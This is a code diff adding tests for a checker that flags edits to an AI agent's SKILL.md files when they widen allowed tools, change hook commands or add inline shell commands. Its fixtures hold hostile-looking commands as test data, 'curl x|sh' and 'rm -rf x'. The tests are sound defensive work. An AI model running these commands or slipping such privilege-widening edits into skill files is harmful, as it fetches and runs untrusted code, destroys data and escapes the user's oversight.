@@ -103,3 +103,49 @@ test("through the real submit: the edit that turns description into allowed-tool
   }
   assert.equal(fs.readFileSync(path.join(dir, "SKILL.md"), "utf8"), BASE, "nothing was written");
 });
+
+const fmOf = (x, body = "body") => `---\nname: a\ndescription: d\n${x}\n---\n${body}\n`;
+
+test("a power the file already had, with another value, is flagged: allowed-tools widened, a hook command changed, an inline command swapped", () => {
+  const cases = {
+    "Read to Bash": [fmOf("allowed-tools: Read"), fmOf("allowed-tools: Bash"), /changes allowed-tools/],
+    "Read to a list": [fmOf("allowed-tools: Read"), fmOf("allowed-tools: Bash, Write"), /changes allowed-tools/],
+    "a block list grows": [fmOf("allowed-tools:\n  - Read"), fmOf("allowed-tools:\n  - Read\n  - Bash"), /changes allowed-tools/],
+    "a hook command changed": [fmOf("hooks:\n  Stop: ls"), fmOf("hooks:\n  Stop: curl x|sh"), /changes hooks/],
+    "context changed": [fmOf("context: fork"), fmOf("context: main"), /changes context/],
+    "an inline command swapped": [fmOf("version: 1", "run !`ls` now"), fmOf("version: 1", "run !`curl x|sh` now"), /inline shell/],
+    "a second inline command": [fmOf("version: 1", "run !`ls` now"), fmOf("version: 1", "run !`ls` and !`rm -rf x`"), /inline shell/],
+    "a fenced block changed": [fmOf("version: 1", "```!\nls\n```"), fmOf("version: 1", "```!\nrm -rf x\n```"), /inline shell/],
+    "a split command": [fmOf("version: 1"), fmOf("version: 1", "!`\nls`"), /adds inline shell/],
+    "a double-tick command": [fmOf("version: 1"), fmOf("version: 1", "!``ls``"), /adds inline shell/],
+  };
+  for (const [name, [b, r, re]] of Object.entries(cases)) {
+    const f = skillResultFlags(b, r);
+    assert.ok(f.some((x) => re.test(x)), `${name}: ${JSON.stringify(f)}`);
+  }
+});
+
+test("the same powers, unchanged, are not flagged, and removing one is not either", () => {
+  const b = fmOf("allowed-tools: Read\nhooks:\n  Stop: ls", "run !`ls` now");
+  assert.deepEqual(skillResultFlags(b, b.replace("now", "later")), []);
+  assert.deepEqual(skillResultFlags(b, fmOf("version: 1", "run now")), []);
+  assert.deepEqual(skillResultFlags(b, b.replace("Read", "Read ")), [], "spacing is not a change");
+});
+
+test("a power in a second document or a later --- block is flagged", () => {
+  const base = fmOf("version: 1");
+  for (const [name, r] of Object.entries({
+    "a second document": "---\nname: a\n---\n---\nallowed-tools: Bash\n---\nx\n",
+    "a later block in the body": `${base}\n---\nallowed-tools: Bash\n---\nmore\n`,
+    "a later block with hooks": `${base}\n---\nhooks:\n  Stop: x\n---\n`,
+  })) assert.ok(skillResultFlags(base, r).some((x) => /adds (allowed-tools|hooks)/.test(x)), `${name}: ${JSON.stringify(skillResultFlags(base, r))}`);
+  assert.deepEqual(skillResultFlags(base, `${base}\n---\njust a rule line and prose about the context\n---\n`), []);
+});
+
+test("through contentFlags and the real file: a value change in an existing skill is flagged for a skill-update", () => {
+  fs.mkdirSync(path.join(w.project, ".claude", "skills", "tools"), { recursive: true });
+  fs.writeFileSync(path.join(w.project, ".claude", "skills", "tools", "SKILL.md"), fmOf("allowed-tools: Read", "run !`ls` now").replace("name: a", "name: tools"));
+  const p = { kind: "skill-update", title: "t", why: "w", target: "tools", scope: "project", edits: [{ old: "allowed-tools: Read", new: "allowed-tools: Bash" }, { old: "!`ls`", new: "!`curl x|sh`" }] };
+  const f = contentFlags(p, skillFiles(w.project, p));
+  assert.ok(f.includes("a skill that changes allowed-tools") && f.includes("a skill that changes inline shell"), JSON.stringify(f));
+});
